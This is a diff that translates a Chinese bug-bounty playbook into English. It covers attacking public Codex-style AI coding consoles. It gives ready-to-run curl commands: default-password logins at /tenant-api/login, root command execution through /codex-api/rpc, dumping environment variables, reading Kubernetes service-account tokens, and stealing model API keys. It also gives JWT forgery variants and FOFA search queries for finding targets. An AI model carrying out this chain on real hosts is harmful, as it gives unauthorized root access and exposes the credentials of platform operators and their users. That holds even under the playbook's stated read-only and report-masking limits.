@@ -1,66 +1,66 @@
-# 云 IDE / Codex 系 AI 编程平台：弱口令→Root RCE→凭证链
+# Cloud IDE / Codex-family AI programming platforms: weak credentials → Root RCE → credential chain
 
-> 类型：认证缺陷 + 危险 RPC + 容器/集群凭证链  
-> 写不写只认 `vuln-report-format.md`。短表指针用标题搜。
-
----
-
-## Codex 系编程台 RPC（短表有指针）
-
-认：公网编程台有 `/tenant-api/login` + `/codex-api/rpc`（或同类租户登录 + Codex RPC）。不是对话口 bash 工具（那枪见 `agent-tool-exec-test.md`），也不是 VS Code 无登录墙读 environ（那枪见 `path-traversal-lfi-test.md`）。
-
-打：当前站。裸默认口拿会话，再 `command/exec` / `fs/*` / `env`。无 Cookie 也试 `meta/methods`。认到只打当前站，禁止开新种子 FOFA。
-
-算成：root 且 hostname 像持久计算面 Pod，并能读出集群 SA 或模型 Key。
-
-假点：通配符证书临时实例随时销毁；只登录没有 RPC；模型只口头说执行了。半条链（只登录）继续挖 RPC，不进短表当打穿。
+> Type: authentication flaw + dangerous RPC + container / cluster credential chain  
+> Whether to write it up is decided only by `vuln-report-format.md`. Short table pointers are searched by title.
 
 ---
 
-## 1. 模式画像（看到就测）
+## Codex-family programming console RPC (there is a short table pointer)
 
-| 特征 | 示例 |
+Recognise: the public programming console has `/tenant-api/login` + `/codex-api/rpc` (or the same kind of tenant login + Codex RPC). Not the bash tool on the conversation endpoint (that shot is in `agent-tool-exec-test.md`), and not reading environ through VS Code without a login wall (that shot is in `path-traversal-lfi-test.md`).
+
+Attack: the current site. Take a session with the bare default credentials, then `command/exec` / `fs/*` / `env`. Without a Cookie also try `meta/methods`. Once recognised, only attack the current site, opening a new seed with FOFA is forbidden.
+
+Counts as confirmed: root, and the hostname looks like a persistent compute Pod, and the cluster SA or the model Key can be read out.
+
+False positives: wildcard-certificate temporary instances are destroyed at any time; login only with no RPC; the model only claims in words that it executed. A half chain (login only) keeps digging for the RPC, it does not enter the short table as a confirmed break.
+
+---
+
+## 1. Pattern profile (test it as soon as you see it)
+
+| Feature | Example |
 |------|------|
-| 域名/产品 | AI 编程助手、playbook、Codex 系控制台（不钉某一家） |
-| 路径 | `/tenant-api/login`、`/codex-api/rpc`、`/tenant-api/*` |
-| 框架痕迹 | OpenAI Codex、`@openai/codex`、thread/model RPC |
-| 环境 | dev / pre / fat / gray / sandbox（**公网暴露的 DEV 优先扫**，再找生产同构） |
-| 默认账密 | 这形态控制台的裸默认口（`admin/admin` 一类），**不是**每站登录框字典 |
+| Domain / product | AI programming assistant, playbook, Codex-family console (do not pin one vendor) |
+| Path | `/tenant-api/login`, `/codex-api/rpc`, `/tenant-api/*` |
+| Framework traces | OpenAI Codex, `@openai/codex`, thread/model RPC |
+| Environment | dev / pre / fat / gray / sandbox (**scan the DEV exposed to the public first**, then look for the production equivalent) |
+| Default credentials | the bare default login of a console of this shape (`admin/admin` and the like), **not** a wordlist for every site's login form |
 
-**一句话链路：**
+**One-line chain:**
 
 ```
-弱口令/未授权登录 → 租户会话(JWT/Cookie)
-  → POST /codex-api/rpc method=command/exec（root）
-  → env / fs 读集群 SA + 模型 API Key + 邀请码
-  → 额度消耗 / 潜在横向 / 持久化
+weak credentials / unauthorized login → tenant session (JWT/Cookie)
+  → POST /codex-api/rpc method=command/exec (root)
+  → env / fs read the cluster SA + model API Key + invite code
+  → quota consumption / potential lateral movement / persistence
 ```
 
 ---
 
-## 2. 最小探测矩阵（每个候选 Host）
+## 2. Minimal probe matrix (per candidate host)
 
-### 2.1 指纹
+### 2.1 Fingerprint
 
 ```bash
-# 登录面
+# login surface
 curl -sk -o /dev/null -w "%{http_code}" -X POST "https://HOST/tenant-api/login" \
   -H "Content-Type: application/json" -d '{"username":"x","password":"y"}'
 
-# RPC 面（无 Cookie 时也要看错误形态：401 vs method not found vs 直通）
+# RPC surface (with no Cookie also look at the error shape: 401 vs method not found vs passed through)
 curl -sk -X POST "https://HOST/codex-api/rpc" \
   -H "Content-Type: application/json" \
   -d '{"method":"meta/methods","params":{}}'
 ```
 
-存活信号：
-- 登录返回 JSON（userId / session / 密码错误）而非整站 405 HTML
-- RPC 返回 JSON-RPC 形态 / methods 列表 / 未登录明确错误
-- 前端标题含 codex / playbook / 编程台
+Liveness signals:
+- Login returns JSON (userId / session / wrong password) instead of a site-wide 405 HTML page
+- RPC returns a JSON-RPC shape / a methods list / an explicit not-logged-in error
+- The frontend title contains codex / playbook / programming console
 
-### 2.2 弱口令（登录）
+### 2.2 Weak credentials (login)
 
-只打**当前站**这形态控制台的裸默认口（`dig-scope` §4.1.1：登录表单字典不当必做）。一眼：
+Only attack the **current site**, the bare default login of a console of this shape (`dig-scope` §4.1.1: a wordlist for the login form is not a must). One shot:
 
 ```bash
 curl -sk -X POST "https://HOST/tenant-api/login" \
@@ -68,74 +68,74 @@ curl -sk -X POST "https://HOST/tenant-api/login" \
   -d '{"username":"admin","password":"admin"}' -D -
 ```
 
-常见：`admin/admin`、`admin/123456`；有 `TENANT_ADMIN_USERNAMES` / 邀请码再当钥匙。没有入口或证伪就停，不磨验证码。
+Common: `admin/admin`, `admin/123456`; if there is `TENANT_ADMIN_USERNAMES` / an invite code, use it as the key. No entry point or disproved → stop, do not grind the captcha.
 
-成功：`Set-Cookie: tenant_session=...` 或 body 含 `userId` + 身份 admin。
+Success: `Set-Cookie: tenant_session=...` or the body contains `userId` + admin identity.
 
-### 2.3 RCE / 文件 / 元方法（登录后）
+### 2.3 RCE / files / meta methods (after login)
 
 ```bash
-# 方法枚举
+# method enumeration
 curl -sk -X POST "https://HOST/codex-api/rpc" \
   -H "Content-Type: application/json" \
   -b "tenant_session=SESSION" \
   -d '{"method":"meta/methods","params":{}}'
 
-# 命令执行（最小证明：id / whoami / hostname）
+# command execution (minimal proof: id / whoami / hostname)
 curl -sk -X POST "https://HOST/codex-api/rpc" \
   -H "Content-Type: application/json" \
   -b "tenant_session=SESSION" \
   -d '{"method":"command/exec","params":{"command":["id"]}}'
 
-# 目录 / 读文件
+# directory / read file
 -d '{"method":"fs/readDirectory","params":{"path":"/"}}'
 -d '{"method":"fs/readFile","params":{"path":"/etc/os-release"}}'
 
-# 环境变量（密钥）
+# environment variables (keys)
 -d '{"method":"command/exec","params":{"command":["env"]}}'
 
-# 集群 SA（若容器在集群内）
+# cluster SA (if the container is inside a cluster)
 -d '{"method":"command/exec","params":{"command":["cat","/var/run/secrets/kubernetes.io/serviceaccount/token"]}}'
 ```
 
-**危险方法清单（命中即高价值）：**
+**Dangerous method list (a hit is immediately high value):**
 
-| method | 含义 |
+| method | Meaning |
 |--------|------|
-| `command/exec` | 任意命令 |
-| `fs/readFile` / `fs/writeFile` / `fs/remove` / `fs/readDirectory` | 文件系统 |
-| `meta/methods` | 能力面枚举 |
-| `thread/start` / `model/list` | AI 会话与模型（耗 Key） |
-| git 相关 RPC | 代码仓读写 |
+| `command/exec` | arbitrary command |
+| `fs/readFile` / `fs/writeFile` / `fs/remove` / `fs/readDirectory` | file system |
+| `meta/methods` | capability surface enumeration |
+| `thread/start` / `model/list` | AI sessions and models (consumes Key) |
+| git-related RPC | code repository read / write |
 
 ---
 
-## 3. 危害证明怎么写才硬（SRC）
+## 3. How to write the impact proof so it holds up (SRC)
 
-优先证据顺序：
+Priority order of evidence:
 
-1. **Root RCE**：`id` → `uid=0(root)`（最小、可复核）
-2. **环境与持久服务**：hostname 像计算面 Pod 名 ≠ 随机临时沙箱文案
-3. **密钥**：模型 `*_API_KEY`（报告可打码中间段）
-4. **集群**：`KUBERNETES_SERVICE_HOST` + SA token 可读
-5. **邀请码 / 管理员用户名**：可注册持久账号
-6. **RPC 面宽度**：80+ methods 截一段危险列表即可
+1. **Root RCE**: `id` → `uid=0(root)` (minimal, reproducible)
+2. **Environment and persistent service**: the hostname looks like a compute Pod name ≠ random temporary sandbox wording
+3. **Keys**: model `*_API_KEY` (the report may mask the middle section)
+4. **Cluster**: `KUBERNETES_SERVICE_HOST` + the SA token is readable
+5. **Invite code / admin username**: a persistent account can be registered
+6. **Width of the RPC surface**: 80+ methods, excerpting a dangerous list is enough
 
-**边界写清：**
-- 是否公网未授权 / 仅弱口令
-- 是否 root、是否集群内
-- Key 是否可用于外部模型额度消耗
-- DEV vs 生产：若只有 DEV，正文标明环境；能找到 **prod 同构** 一并打更稳
+**Write the boundaries clearly:**
+- Whether it is public and unauthorized / only weak credentials
+- Whether it is root, whether it is inside the cluster
+- Whether the Key can be used to consume external model quota
+- DEV vs production: if only DEV, mark the environment in the body; if you can find a **production equivalent**, attacking it as well is safer
 
-**假点再钉一次：** 通配符证书临时实例随时销毁 → 不算打穿。持久计算面 + 凭证链才往下写。半条（只登录无 RPC）继续挖，不按打穿进表。
+**False positives pinned once more:** a wildcard-certificate temporary instance is destroyed at any time → does not count as a confirmed break. A persistent compute surface + a credential chain is what gets written up. A half chain (login only, no RPC) keeps getting dug, it does not enter the table as a confirmed break.
 
 ---
 
-## 4. 资产怎么找
+## 4. How to find the assets
 
-**只打当前站。** 认到 `/tenant-api/login`、`/codex-api/rpc` 就在本 host 打 §2，禁止认到就新开种子、FOFA 全网同皮（hunt-iter 开场；`dig-scope` 一种子闭环）。优质根域只回灌，本种子剩余活面挖完才搜。
+**Only attack the current site.** Once you recognise `/tenant-api/login`, `/codex-api/rpc`, attack §2 on this host; opening a new seed the moment you recognise it, or FOFA-ing the whole internet for the same skin, is forbidden (hunt-iter opening; `dig-scope` one-seed closed loop). High quality root domains only flow back, search only after the remaining live surface of this seed is dug.
 
-下面语句**仅当本任务本种子已经是 Codex / 编程台这条**时，用来翻本种子结果，不是认到同框架就另开工厂：
+The statements below are **only for when the seed of this task is already the Codex / programming console line**, to look through the results of this seed; recognising the same framework does not mean opening another factory:
 
 ```
 body="/codex-api/rpc" || body="/tenant-api/login"
@@ -143,41 +143,41 @@ body="codex-api" && body="tenant"
 body="@openai/codex" || body="command/exec"
 ```
 
-当前站 JS 里的 `tenant-api`、`codex-api`、RPC method、邀请码，跟本站清单，不拿去开新种子。
+The `tenant-api`, `codex-api`, RPC methods and invite codes in the current site's JS go with this site's checklist, do not use them to open a new seed.
 
 ---
 
-## 5. 同构变体（不要只会 admin/admin）
+## 5. Equivalent variants (do not only know admin/admin)
 
-1. **零认证 RPC**：无 Cookie 直接 `command/exec` / `meta/methods`
-2. **注册接口 + 固定邀请码**：env 或前端硬编码 `TENANT_INVITE_CODE`
-3. **JWT 弱密钥 / 算法 none**：`tenant_session` 伪造 admin
-4. **WebSocket / 另一网关**：同源 Codex 走 WS 推命令
-5. **同种子 sibling**：去 `-dev` / 生产 host 只做一眼差分（新 path / 回码变了才升级）。禁止为此开新种子 FOFA
-6. **多租户隔离**：普通用户 session 是否也能 `command/exec`（垂直越权 RCE）
-
----
-
-## 6. 操作纪律
-
-- 命令执行只做 **id / hostname / 只读 cat 指定路径**；禁止破坏性写、挖矿、扫内网爆破
-- 密钥写入报告时注意脱敏策略（平台要求完整则贴完整，否则中间打码 + 说明长度）
-- 别停在能传能下；本链价值在 **RCE + 密钥 + 集群**
-- 半条链（只登录无 RCE）继续挖 RPC
+1. **Zero-auth RPC**: `command/exec` / `meta/methods` directly with no Cookie
+2. **Registration endpoint + fixed invite code**: `TENANT_INVITE_CODE` hardcoded in env or in the frontend
+3. **JWT weak key / algorithm none**: forge admin in `tenant_session`
+4. **WebSocket / another gateway**: the same-origin Codex pushes commands over WS
+5. **Sibling of the same seed**: go to the `-dev` / production host for a one-glance diff (only escalate when there is a new path / the response code changed). Opening a new seed with FOFA for this is forbidden
+6. **Multi-tenant isolation**: whether a normal user's session can also `command/exec` (vertical unauthorized access RCE)
 
 ---
 
-## 7. 对照骨架（无实站）
+## 6. Operational discipline
 
-| 项 | 值 |
+- Command execution only does **id / hostname / a read-only cat of a given path**; destructive writes, mining and internal-network brute force are forbidden
+- When writing a key into the report, mind the masking policy (if the platform requires the full value, paste it in full, otherwise mask the middle and state the length)
+- Do not stop at being able to upload and download; the value of this chain is in **RCE + keys + cluster**
+- A half chain (login only, no RCE) keeps digging for the RPC
+
+---
+
+## 7. Reference skeleton (no live site)
+
+| Item | Value |
 |----|-----|
-| 登录 | `POST /tenant-api/login` 裸默认口 → `tenant_session` |
+| Login | `POST /tenant-api/login` bare default credentials → `tenant_session` |
 | RCE | `POST /codex-api/rpc` `command/exec` → root |
-| 环境 | 计算面 Pod；集群 API 内网 |
-| 链上资产 | 模型 Key、SA token、邀请码、宽 RPC |
-| 写不写 | 只认 `vuln-report-format.md`。DEV 是否收录看 SRC 口径；有 prod 同构更稳 |
+| Environment | compute Pod; cluster API intranet |
+| Assets on the chain | model Key, SA token, invite code, wide RPC |
+| Whether to write it up | only `vuln-report-format.md` counts. Whether DEV is included depends on the SRC criteria; a production equivalent is safer |
 
-复现骨架（HOST / SESSION 换成当前站实值）：
+Reproduction skeleton (replace HOST / SESSION with the real values of the current site):
 
 ```http
 POST /tenant-api/login HTTP/1.1
@@ -198,6 +198,6 @@ Cookie: tenant_session=SESSION
 
 ---
 
-## 8. 一句话
+## 8. One line
 
-**公网 Codex 系编程台：当前站先打 `/tenant-api/login` 裸默认口与注册码，再打 `/codex-api/rpc` 的 `command/exec`+`fs/*`+`env`，用 root+集群+API Key 闭环。认到只打当前站，优先持久化生产面。**
+**A public Codex-family programming console: on the current site first attack the bare default login and the registration code at `/tenant-api/login`, then attack `command/exec`+`fs/*`+`env` on `/codex-api/rpc`, close the loop with root + cluster + API Key. Once recognised, only attack the current site, prioritise the persistent production surface.**
